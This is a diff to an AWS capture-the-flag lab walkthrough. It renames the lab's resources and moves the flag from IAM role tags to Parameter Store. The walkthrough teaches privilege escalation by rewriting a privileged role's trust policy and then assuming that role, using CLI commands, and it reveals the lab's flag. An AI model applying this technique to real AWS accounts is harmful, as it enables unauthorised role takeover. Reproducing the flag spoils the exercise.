@@ -32,7 +32,7 @@ Assume the lab entry role using the role ARN provided by the lab deployment:
 
 ```bash
 # Replace with your specific role ARN from the deployment output
-ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/specter-lab-updateassumerolepolicy-entry"
+ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/aws-lab-updateassumerolepolicy-entry"
 
 # Assume the role and get temporary credentials
 CREDS=$(aws sts assume-role --role-arn "$ROLE_ARN" --role-session-name lab-session --query 'Credentials.[AccessKeyId,SecretAccessKey,SessionToken]' --output text)
@@ -55,7 +55,7 @@ Expected output:
 {
   "UserId": "AROA...:lab-session",
   "Account": "123456789012",
-  "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-updateassumerolepolicy-entry/lab-session"
+  "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-updateassumerolepolicy-entry/lab-session"
 }
 ```
 
@@ -84,7 +84,7 @@ aws iam list-role-policies --role-name $ROLE_NAME | jq
 
 # Get the policy document
 aws iam get-role-policy \
-  --role-name $ROLE_NAME --policy-name specter-lab-updateassumerolepolicy-entry-policy | jq
+  --role-name $ROLE_NAME --policy-name aws-lab-updateassumerolepolicy-entry-policy | jq
 ```
 
 You should see you have:
@@ -103,12 +103,12 @@ aws iam list-roles --query 'Roles[*].[RoleName,Arn,Description]' --output table 
 
 Look for the privileged role:
 ```
-specter-lab-updateassumerolepolicy-privileged
+aws-lab-updateassumerolepolicy-privileged
 ```
 
 Save the role name:
 ```bash
-TARGET_ROLE="specter-lab-updateassumerolepolicy-privileged"
+TARGET_ROLE="aws-lab-updateassumerolepolicy-privileged"
 ```
 
 ### Step 4: Examine the Target Role
@@ -144,10 +144,10 @@ aws iam list-role-policies --role-name $TARGET_ROLE | jq
 
 # Get inline policy details
 aws iam get-role-policy \ 
-  --role-name $TARGET_ROLE --policy-name specter-lab-updateassumerolepolicy-privileged-policy | jq
+  --role-name $TARGET_ROLE --policy-name aws-lab-updateassumerolepolicy-privileged-policy | jq
 ```
 
-You'll see the role has permission to read the flag from the IAM role tags!
+You'll see the role has permission to read the flag from Parameter Store.
 
 ### Step 6: Attempt to Assume the Role (Will Fail)
 
@@ -161,7 +161,7 @@ aws sts assume-role \ | jq
 Expected error:
 ```
 An error occurred (AccessDenied) when calling the AssumeRole operation:
-User: arn:aws:iam::123456789012:user/specter-lab-updateassumerolepolicy-user
+User: arn:aws:iam::123456789012:user/aws-lab-updateassumerolepolicy-user
 is not authorized to perform: sts:AssumeRole on resource: ...
 ```
 
@@ -211,7 +211,7 @@ Expected output (with your actual role ARN):
   "Statement": [{
     "Effect": "Allow",
     "Principal": {
-      "AWS": "arn:aws:iam::123456789012:role/specter-lab-updateassumerolepolicy-entry"
+      "AWS": "arn:aws:iam::123456789012:role/aws-lab-updateassumerolepolicy-entry"
     },
     "Action": "sts:AssumeRole"
   }]
@@ -293,7 +293,7 @@ Expected output:
 {
   "UserId": "AROA...:escalation-session",
   "Account": "123456789012",
-  "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-updateassumerolepolicy-privileged/escalation-session"
+  "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-updateassumerolepolicy-privileged/escalation-session"
 }
 ```
 
@@ -306,7 +306,7 @@ Notice the ARN shows you're using an **assumed-role** session!
 Now with the privileged role's credentials, retrieve the flag:
 
 ```bash
-aws iam get-role --role-name specter-lab-updateassumerolepolicy-flag-holder --query 'Role.Tags[?Key==`flag`].Value'  | jq
+aws ssm get-parameter --name /aws-labs/aws-lab/updateassumerolepolicy/flag --with-decryption --query 'Parameter.Value' --output text
 ```
 
 Expected output:
@@ -314,11 +314,7 @@ Expected output:
 SPECTER:upd4t3_trust_p0l1cy_pwn3d
 ```
 
-To see the full congratulations message:
-
-```bash
-aws iam list-role-tags --role-name specter-lab-updateassumerolepolicy-flag-holder | jq
-```
+The role's privilege is scoped to reading the SecureString parameter for this lab.
 
 ## Understanding the Attack
 
